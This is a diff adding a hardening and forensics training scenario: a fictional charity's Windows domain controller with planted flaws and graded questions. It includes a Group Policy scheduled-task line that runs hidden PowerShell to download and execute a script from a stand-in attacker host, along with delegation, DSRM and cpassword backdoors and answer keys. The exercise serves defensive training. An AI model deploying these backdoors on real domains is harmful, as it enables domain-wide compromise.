@@ -1,0 +1,177 @@
+# Hard · Windows Server 2022 domain controller of a water charity. AD, DNS,
+# file sharing and Remote Desktop are REQUIRED. The intruder worked through
+# Active Directory itself: attributes, delegation, Group Policy Preferences
+# in SYSVOL, and registry places specific to a domain controller.
+bluefire: 1
+id: winserver2022-moorland-hard
+name: Moorland Water Trust Domain Controller
+target: {os: windows-server, versions: ["2022"]}
+difficulty: hard
+seed: 91664
+domain: moorland.internal
+
+story:
+  company: Moorland Water Trust
+  text: |
+    The Moorland Water Trust restores peat bogs and monitors the streams that
+    feed the reservoirs on the moor. This Windows Server 2022 machine is the
+    trust's only domain controller: it runs Active Directory and DNS for the
+    office and the field stations, and holds the shared folders. All of that
+    must keep working. Ffion, the trust's IT volunteer, administers it with
+    Remote Desktop from the field station: Remote Desktop must stay enabled.
+
+    The trust used to pay an IT company to look after the domain; the
+    contract ended in January and the company's accounts should have gone
+    with it. In February the trust's bank rejected a payment change that
+    someone had requested from the finance manager's mailbox. Find out what
+    happened, answer the questions on the desktop and secure the domain
+    controller without interrupting Active Directory, DNS, file sharing or
+    Remote Desktop.
+
+you: {name: ffion}
+users:
+  admins:
+    - {name: gethin, password: "Sphagnum#Curlew47"}
+    - {name: rhiannon, password: "Moorland!Weir62"}
+  standard: [anwen, bedwyr, carys, dafydd, eluned, iolo, mabon, svc_mapper]
+services:
+  critical: [ad, dns, smb, rdp]
+business_dirs: ['C:\Trust']
+firewall: windows
+penalty_points: 6
+engine: {interval: 60, time_limit: 240, stop_penalty: 8, start_button: true}
+
+vars:
+  intruder: {username: true}
+  atkhost: {pick_from: [gpo-cdn.azureedge-sync.net, policy.msupdate-cache.org, sysvol.backup-relay.io]}
+  gpppw: {pick_from: ["Reservoir2024!", "Peatland#88", "Gauge&Weir15"]}
+  descuser: {pick_from: [bedwyr, eluned, mabon]}
+  descpw: {pick_from: ["Welcome2Moor!", "Bogcotton#5", "Kestrel2026"]}
+  deleguser: {pick_from: [dafydd, iolo]}
+
+groups:
+  - {id: passwords, title: Domain password policy, points: 10, mode: proportional}
+  - {id: auditing, title: Audit policy, points: 6, mode: proportional}
+  - {id: firewall, title: Windows Defender Firewall on for every profile, points: 6, mode: proportional}
+  - {id: delegation, title: Constrained delegation with protocol transition removed, points: 10, mode: all_or_nothing}
+
+checks:
+  # Forensics
+  - id: fq-gppsched
+    type: forensics.question
+    points: 7
+    params:
+      question: "A Group Policy preference in SYSVOL creates a scheduled task on every machine in the domain, with an encoded PowerShell command. Which host does the command download from?"
+      answers: ["${atkhost}"]
+  - id: fq-cpassword
+    type: forensics.question
+    points: 7
+    params:
+      question: "Another Group Policy preference in SYSVOL sets a password (the cpassword attribute, encrypted with a key Microsoft published). What is the password?"
+      answers: ["${gpppw}"]
+  - id: fq-desc
+    type: forensics.question
+    points: 6
+    params:
+      question: "One domain user's password is written in plain text in their Active Directory account details. Which user? ( EXAMPLE: jsmith )"
+      answers: ["${descuser}"]
+  - id: fq-lastlogon
+    type: forensics.evidence
+    points: 5
+    params:
+      question: "The IT company's last directory export (C:\\Trust\\IT\\ad-export-2026-01.csv) gives lastLogonTimestamp as raw Windows FILETIME values. On which date (UTC) did the account svc_mapper last log on? ( EXAMPLE: 2026-01-31 )"
+      answers: ["2026-01-29", "29/01/2026", "01/29/2026", "29 January 2026", "January 29 2026"]
+      store: file
+      path: 'C:\Trust\IT\ad-export-2026-01.csv'
+      content: "sAMAccountName,enabled,lastLogonTimestamp\r\ngethin,True,{{filetime:2026-01-30T08:12:44Z}}\r\nrhiannon,True,{{filetime:2026-01-30T09:41:05Z}}\r\nsvc_mapper,True,{{filetime:2026-01-29T02:17:31Z}}\r\ncarys,True,{{filetime:2026-01-28T16:03:58Z}}\r\n"
+
+  # Accounts and Active Directory
+  - {id: rm-intruder, type: user.unauthorized, points: 4, params: {user: "${intruder}"}}
+  - {id: carys-acctops, type: win.group_member, points: 6, params: {group: Account Operators, user: carys}}
+  - {id: mapper-gpp, type: user.weak_password, points: 5, params: {user: svc_mapper, password: "${gpppw}"}}
+  - {id: desc-weak, type: user.weak_password, points: 4, params: {user: "${descuser}", password: "${descpw}"}}
+  - id: desc-password
+    type: win.ad_attribute
+    points: 5
+    params:
+      object: "${descuser}"
+      attribute: description
+      plant: "Field station laptop. Temp password ${descpw} until IT resets it"
+      expect: "!~${descpw}"
+      title: "A user's password is no longer written in their AD description"
+      fix: "Active Directory Users and Computers → the user → General → Description: remove the password (and change it, since anyone in the domain could read it)."
+  - id: deleg-targets
+    type: win.ad_attribute
+    group: delegation
+    params:
+      object: "${deleguser}"
+      attribute: msDS-AllowedToDelegateTo
+      plant: "ldap/moorland-dc.moorland.internal;cifs/moorland-dc.moorland.internal"
+      title: "An ordinary user may no longer delegate to LDAP and file sharing on the domain controller"
+      fix: "Active Directory Users and Computers → the user → Delegation → \"Do not trust this user for delegation\" (or `Set-ADUser <user> -Clear msDS-AllowedToDelegateTo`). Delegation to LDAP on a domain controller lets the account act as any user there, DCSync included."
+  - {id: deleg-t2a, type: win.ad_account, group: delegation, params: {user: "${deleguser}", setting: protocol_transition}}
+  - {id: notreqd, type: win.ad_account, points: 4, params: {user: anwen, setting: not_required}}
+  - id: maq
+    type: win.ad_attribute
+    points: 4
+    params:
+      object: domain
+      attribute: ms-DS-MachineAccountQuota
+      plant: "10"
+      expect: "0"
+      title: "Ordinary users can no longer add computers to the domain (ms-DS-MachineAccountQuota is 0)"
+      fix: "`Set-ADDomain -Identity moorland.internal -Replace @{'ms-DS-MachineAccountQuota'='0'}` (ADSI Edit → the domain object works too). With the default of 10, any user can create computer accounts, a step in several privilege-escalation attacks."
+
+  # Policy
+  - {id: pw-length, type: win.secpol, group: passwords, params: {key: MinimumPasswordLength, expect: ">=10", plant: "4"}}
+  - {id: pw-history, type: win.secpol, group: passwords, params: {key: PasswordHistorySize, expect: ">=5", plant: "0"}}
+  - {id: lockout, type: win.secpol, group: passwords, params: {key: LockoutBadCount, expect: "~^([1-9]|10)$", plant: "0"}}
+  - {id: au-dsaccess, type: win.audit, group: auditing, params: {subcategory: Directory Service Changes}}
+  - {id: au-kerb, type: win.audit, group: auditing, params: {subcategory: Kerberos Service Ticket Operations}}
+
+  # Requirements
+  - id: rdp-keep
+    type: win.registry_keep
+    points: -8
+    params:
+      key: 'HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server'
+      value: fDenyTSConnections
+      expect: "0"
+      data: "0"
+      title: "Remote Desktop stays enabled"
+      prose: "Ffion administers the domain controller with Remote Desktop from the field station, so Remote Desktop must stay enabled."
+
+  # SYSVOL and domain-controller persistence
+  - id: gpp-task
+    type: backdoor.line
+    points: 7
+    params:
+      path: 'C:\Windows\SYSVOL\domain\Policies\{31B2F340-016D-11D2-945F-00C04FB984F9}\MACHINE\Preferences\ScheduledTasks\ScheduledTasks.xml'
+      header: "<?xml version=\"1.0\" encoding=\"utf-8\"?>\r\n"
+      line: "<ScheduledTasks clsid=\"{CC63F200-7309-4ba0-B154-A71CD118DBCC}\"><ImmediateTaskV2 clsid=\"{9756B581-76EC-4169-9AFC-0CA8D43ADB5F}\" name=\"Moorland Telemetry Sync\" image=\"0\" changed=\"2026-01-29 02:21:40\" uid=\"{5E2B7A90-3C14-4D6E-8F21-A9B04C7D3E58}\"><Properties action=\"C\" name=\"Moorland Telemetry Sync\" runAs=\"NT AUTHORITY\\System\" logonType=\"S4U\"><Task version=\"1.3\"><Actions Context=\"Author\"><Exec><Command>powershell.exe</Command><Arguments>-NoProfile -WindowStyle Hidden -EncodedCommand {{psenc:IEX (New-Object Net.WebClient).DownloadString('https://${atkhost}/t/sync.ps1')}}</Arguments></Exec></Actions></Task></Properties></ImmediateTaskV2></ScheduledTasks>"
+      needle: "Moorland Telemetry Sync"
+      comment: "#"
+      title: "The Default Domain Policy no longer pushes a SYSTEM task with an encoded command to every machine"
+      fix: "Group Policy Management → Default Domain Policy → Computer Configuration → Preferences → Control Panel Settings → Scheduled Tasks: delete \"Moorland Telemetry Sync\" (or delete ScheduledTasks.xml under the policy's MACHINE\\Preferences in SYSVOL)."
+  - id: gpp-groups
+    type: backdoor.line
+    points: 6
+    params:
+      path: 'C:\Windows\SYSVOL\domain\Policies\{31B2F340-016D-11D2-945F-00C04FB984F9}\MACHINE\Preferences\Groups\Groups.xml'
+      header: "<?xml version=\"1.0\" encoding=\"utf-8\"?>\r\n"
+      line: "<Groups clsid=\"{3125E937-EB16-4b4c-9934-544FC6D24D26}\"><User clsid=\"{DF5F1855-51E5-4d24-8B1A-D9BDE98BA1D1}\" name=\"svc_mapper\" image=\"2\" changed=\"2025-11-03 10:02:17\" uid=\"{8C0E4F27-1B9D-4A63-B5E2-6D7F3A0C9B14}\"><Properties action=\"U\" newName=\"\" fullName=\"Drive mapper\" description=\"Maps the trust shares\" cpassword=\"{{cpassword:${gpppw}}}\" changeLogon=\"0\" noChange=\"1\" neverExpires=\"1\" acctDisabled=\"0\" userName=\"svc_mapper\"/></User></Groups>"
+      needle: "cpassword=\""
+      comment: "#"
+      title: "SYSVOL no longer holds a Group Policy preference with a decryptable password"
+      fix: "Delete the Groups.xml preference (Group Policy Management → Default Domain Policy → Preferences → Local Users and Groups), then change svc_mapper's password, which every domain user could read."
+  - {id: time-provider, type: win.registry, points: 6, params: {title: "The Windows Time service no longer has an unknown time provider DLL registered", key: 'HKLM\SYSTEM\CurrentControlSet\Services\W32Time\TimeProviders\MoorlandSync', value: DllName, type: REG_SZ, plant: 'C:\Windows\System32\mwtsync.dll', expect: "~^(none)?$", default: "none"}}
+  - {id: dsrm-logon, type: win.registry, points: 6, params: {title: "The Directory Services Restore Mode administrator can no longer sign in over the network", key: 'HKLM\SYSTEM\CurrentControlSet\Control\Lsa', value: DsrmAdminLogonBehavior, plant: "2", expect: "~^[01]$", default: "0"}}
+  - {id: ldap-cb, type: win.registry, points: 4, params: {title: "LDAP channel binding is enforced", key: 'HKLM\SYSTEM\CurrentControlSet\Services\NTDS\Parameters', value: LdapEnforceChannelBinding, plant: "0", expect: ">=1", default: "0"}}
+  - {id: dns-blocklist, type: win.registry, points: 5, params: {title: "The DNS server's global query block list (wpad, isatap) is on again", key: 'HKLM\SYSTEM\CurrentControlSet\Services\DNS\Parameters', value: EnableGlobalQueryBlockList, plant: "0", expect: "1", default: "1"}}
+  - {id: hidden-share, type: win.share, points: 5, params: {name: "Deploy$", path: 'C:\Deploy'}}
+
+  # Firewall
+  - {id: fw-domain, type: win.firewall_profile, group: firewall, params: {profile: domain}}
+  - {id: fw-private, type: win.firewall_profile, group: firewall, params: {profile: private}}
+  - {id: fw-public, type: win.firewall_profile, group: firewall, params: {profile: public}}
+  - {id: rm-export, type: file.prohibited, points: 3, params: {path: "~carys/Documents/bank-mandates-plain.txt", kind: pii}}
